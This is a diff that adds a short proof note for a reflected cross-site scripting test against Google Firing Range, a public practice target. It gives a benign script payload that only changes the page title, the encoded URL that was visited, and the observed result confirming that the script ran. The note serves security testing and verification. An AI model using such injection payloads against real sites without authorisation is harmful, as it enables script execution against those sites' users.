@@ -1,0 +1,15 @@
+Independent browser execution proof — Google Firing Range (authorized public practice range)
+Date: 2026-12-28 UTC
+Tool: Ego Lite / Chromium via ego-browser; separate from pwn-anything runner (runner does not execute JS)
+Target endpoint: https://public-firing-range.appspot.com/reflected/parameter/body
+
+Harmless payload (sets only document.title to a unique marker; no external request, no storage, no data):
+<script>document.title='PAQ_XSS_PROOF_bc4c16'</script>
+
+Navigated URL (encoded):
+https://public-firing-range.appspot.com/reflected/parameter/body?q=%3Cscript%3Edocument.title%3D%27PAQ_XSS_PROOF_bc4c16%27%3C%2Fscript%3E
+
+Observed via page.evaluate after navigation + wait:
+{"taskSpaceId":348,"marker":"PAQ_XSS_PROOF_bc4c16","expectedTitle":"PAQ_XSS_PROOF_bc4c16","observed":{"title":"PAQ_XSS_PROOF_bc4c16","body":"","href":"https://public-firing-range.appspot.com/reflected/parameter/body?q=%3Cscript%3Edocument.title%3D%27PAQ_XSS_PROOF_bc4c16%27%3C%2Fscript%3E"}}
+
+Interpretation: document.title changed from the normal page title to the marker, demonstrating actual JavaScript execution for this reflected body sink. This confirms that specific endpoint only; the pwn-anything report keeps its generic reflection confidence as `signal` because the runner itself performs no browser execution.
